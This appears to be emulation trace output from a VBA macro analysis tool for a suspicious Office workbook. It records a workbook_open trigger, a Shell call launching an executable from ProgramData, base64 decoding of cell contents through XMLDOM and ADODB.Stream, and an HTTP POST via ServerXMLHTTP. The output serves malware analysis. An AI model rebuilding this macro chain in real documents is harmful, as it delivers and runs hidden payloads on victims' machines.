+VBA:4a87ee5ecd46a3fab735656b77d0e4fea8d3d72f3a6e0fb791999a2dfe8d59d2/Module1.bas:107::distributor , PartialEvaluation , IF Len(Dir(daemon_name)) = 0 -> Len(Dir(daemon_name)) = 0
+VBA:4a87ee5ecd46a3fab735656b77d0e4fea8d3d72f3a6e0fb791999a2dfe8d59d2/Module1.bas:95::RoutineWork , HostAction        , Shell("c:\\programdata\\MyBinder.exe")
+VBA:4a87ee5ecd46a3fab735656b77d0e4fea8d3d72f3a6e0fb791999a2dfe8d59d2/Module1.bas:96::RoutineWork , FullEvaluation    , aDataArray = Array("symetric=Public", "unsyms=macros", "polls=96")
+VBA:4a87ee5ecd46a3fab735656b77d0e4fea8d3d72f3a6e0fb791999a2dfe8d59d2/Module1.bas:97::RoutineWork , PartialEvaluation , Join(Array("symetric=Public", "unsyms=macros", "polls=96"), "&")
+VBA:4a87ee5ecd46a3fab735656b77d0e4fea8d3d72f3a6e0fb791999a2dfe8d59d2/Module1.bas:97::RoutineWork , PartialEvaluation , sData = Join(Array("symetric=Public", "unsyms=macros", "polls=96"), "&")
+VBA:4a87ee5ecd46a3fab735656b77d0e4fea8d3d72f3a6e0fb791999a2dfe8d59d2/Module1.bas:99::RoutineWork , PartialEvaluation , Range(...)
+VBA:4a87ee5ecd46a3fab735656b77d0e4fea8d3d72f3a6e0fb791999a2dfe8d59d2/Module1.bas:144::DecodeBase64 , FullEvaluation    , DecodeBase64()
+VBA:4a87ee5ecd46a3fab735656b77d0e4fea8d3d72f3a6e0fb791999a2dfe8d59d2/Module1.bas:146::DecodeBase64 , EnvEmulation      , CreateObject("Microsoft.XMLDOM")
+VBA:4a87ee5ecd46a3fab735656b77d0e4fea8d3d72f3a6e0fb791999a2dfe8d59d2/Module1.bas:146::DecodeBase64 , FullEvaluation    , With Object(Microsoft.XMLDOM.Element(b64))
+VBA:4a87ee5ecd46a3fab735656b77d0e4fea8d3d72f3a6e0fb791999a2dfe8d59d2/Module1.bas:147::DecodeBase64 , FullEvaluation    , .DataType = "bin.base64"
+VBA:4a87ee5ecd46a3fab735656b77d0e4fea8d3d72f3a6e0fb791999a2dfe8d59d2/Module1.bas:147::DecodeBase64 , PartialEvaluation , .Text = Range(...).Value
+VBA:4a87ee5ecd46a3fab735656b77d0e4fea8d3d72f3a6e0fb791999a2dfe8d59d2/Module1.bas:148::DecodeBase64 , PartialEvaluation , b = .nodeTypedValue
+VBA:4a87ee5ecd46a3fab735656b77d0e4fea8d3d72f3a6e0fb791999a2dfe8d59d2/Module1.bas:149::DecodeBase64 , EnvEmulation      , CreateObject("ADODB.Stream")
+VBA:4a87ee5ecd46a3fab735656b77d0e4fea8d3d72f3a6e0fb791999a2dfe8d59d2/Module1.bas:149::DecodeBase64 , FullEvaluation    , With Object(ADODB.Stream)
+VBA:4a87ee5ecd46a3fab735656b77d0e4fea8d3d72f3a6e0fb791999a2dfe8d59d2/Module1.bas:150::DecodeBase64 , HostAction        , Object(ADODB.Stream).Open()
+VBA:4a87ee5ecd46a3fab735656b77d0e4fea8d3d72f3a6e0fb791999a2dfe8d59d2/Module1.bas:150::DecodeBase64 , FullEvaluation    , .Type = 1
+VBA:4a87ee5ecd46a3fab735656b77d0e4fea8d3d72f3a6e0fb791999a2dfe8d59d2/Module1.bas:150::DecodeBase64 , HostAction        , Object(ADODB.Stream).Write(.nodeTypedValue)
+VBA:4a87ee5ecd46a3fab735656b77d0e4fea8d3d72f3a6e0fb791999a2dfe8d59d2/Module1.bas:150::DecodeBase64 , FullEvaluation    , .Position = 0
+VBA:4a87ee5ecd46a3fab735656b77d0e4fea8d3d72f3a6e0fb791999a2dfe8d59d2/Module1.bas:150::DecodeBase64 , FullEvaluation    , .Type = 2
+VBA:4a87ee5ecd46a3fab735656b77d0e4fea8d3d72f3a6e0fb791999a2dfe8d59d2/Module1.bas:150::DecodeBase64 , FullEvaluation    , .Charset = "utf-8"
+VBA:4a87ee5ecd46a3fab735656b77d0e4fea8d3d72f3a6e0fb791999a2dfe8d59d2/Module1.bas:151::DecodeBase64 , FullEvaluation    , DecodeBase64 = ""
+VBA:4a87ee5ecd46a3fab735656b77d0e4fea8d3d72f3a6e0fb791999a2dfe8d59d2/Module1.bas:152::DecodeBase64 , FullEvaluation    , Object(ADODB.Stream).Close()
+VBA:4a87ee5ecd46a3fab735656b77d0e4fea8d3d72f3a6e0fb791999a2dfe8d59d2/Module1.bas:99::RoutineWork , FullEvaluation    , var5 = ""
+VBA:4a87ee5ecd46a3fab735656b77d0e4fea8d3d72f3a6e0fb791999a2dfe8d59d2/Module1.bas:120::betterleave , FullEvaluation    , betterleave()
+VBA:4a87ee5ecd46a3fab735656b77d0e4fea8d3d72f3a6e0fb791999a2dfe8d59d2/Module1.bas:123::betterleave , EnvEmulation      , CreateObject("MSXML2.ServerXMLHTTP")
+VBA:4a87ee5ecd46a3fab735656b77d0e4fea8d3d72f3a6e0fb791999a2dfe8d59d2/Module1.bas:123::betterleave , FullEvaluation    , Set objHTTP = Object(MSXML2.ServerXMLHTTP)
+VBA:4a87ee5ecd46a3fab735656b77d0e4fea8d3d72f3a6e0fb791999a2dfe8d59d2/Module1.bas:124::betterleave , FullEvaluation    , URL = ""
+VBA:4a87ee5ecd46a3fab735656b77d0e4fea8d3d72f3a6e0fb791999a2dfe8d59d2/Module1.bas:125::betterleave , HostAction        , Object(MSXML2.ServerXMLHTTP).Open("POST", "", false)
+VBA:4a87ee5ecd46a3fab735656b77d0e4fea8d3d72f3a6e0fb791999a2dfe8d59d2/Module1.bas:127::betterleave , HostAction        , Object(MSXML2.ServerXMLHTTP).setRequestHeader("Content-type", "application/x-www-form-urlencoded")
+VBA:4a87ee5ecd46a3fab735656b77d0e4fea8d3d72f3a6e0fb791999a2dfe8d59d2/Module1.bas:129::betterleave , HostAction        , Object(MSXML2.ServerXMLHTTP).send(Join(Array("symetric=Public", "unsyms=macros", "polls=96"), "&"))
+VBA:4a87ee5ecd46a3fab735656b77d0e4fea8d3d72f3a6e0fb791999a2dfe8d59d2/Module1.bas:133::betterleave , FullEvaluation    , betterleave = "HTTP MSXML2.ServerXMLHTTP.Status MSXML2.ServerXMLHTTP.StatusText"
+VBA:4a87ee5ecd46a3fab735656b77d0e4fea8d3d72f3a6e0fb791999a2dfe8d59d2/Module1.bas:133::betterleave , StringValue       , betterleave -> "HTTP MSXML2.ServerXMLHTTP.Status MSXML2.ServerXMLHTTP.StatusText"
+VBA:4a87ee5ecd46a3fab735656b77d0e4fea8d3d72f3a6e0fb791999a2dfe8d59d2/Module1.bas:100::RoutineWork , FullEvaluation    , str_ = "HTTP MSXML2.ServerXMLHTTP.Status MSXML2.ServerXMLHTTP.StatusText"
+VBA:4a87ee5ecd46a3fab735656b77d0e4fea8d3d72f3a6e0fb791999a2dfe8d59d2/Module1.bas:100::RoutineWork , StringValue       , str_ -> "HTTP MSXML2.ServerXMLHTTP.Status MSXML2.ServerXMLHTTP.StatusText"
+VBA:4a87ee5ecd46a3fab735656b77d0e4fea8d3d72f3a6e0fb791999a2dfe8d59d2/ThisWorkbook.cls:22::workbook_open , PartialEvaluation , Sheet4.Copy()
